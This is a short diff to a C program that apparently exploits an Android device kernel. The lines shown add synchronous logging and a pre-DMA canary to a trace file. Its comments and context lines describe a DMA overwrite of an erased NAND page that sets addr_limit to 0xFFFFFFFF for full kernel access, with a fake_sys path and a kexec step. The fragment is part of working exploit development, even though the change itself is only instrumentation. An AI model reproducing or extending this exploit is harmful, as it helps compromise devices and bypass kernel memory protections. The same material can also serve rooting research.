@@ -271,9 +271,16 @@ int main(int argc, char * argv[])
 	pipe(fds);
 
 	/* Open trace file BEFORE DMA while kernel state is clean.
-	 * Written via fake_sys after DMA for stage-by-stage visibility. */
+	 * O_SYNC forces each write to stable storage before returning,
+	 * so kexec can't wipe unflushed page cache. */
 	trace_fd = open("/data/local/tmp/nandpwn_trace.log",
-			O_WRONLY | O_CREAT | O_TRUNC, 0644);
+			O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0644);
+
+	/* Pre-DMA canary: confirms write path works before clobber */
+	if (trace_fd >= 0) {
+		write(trace_fd, "pre_dma\n", 8);
+		fsync(trace_fd);
+	}
 
 	/* Page 0x268c is erased (all 0xFF) — confirmed by scan.
 	 * addr_limit becomes 0xFFFFFFFF = full kernel access.
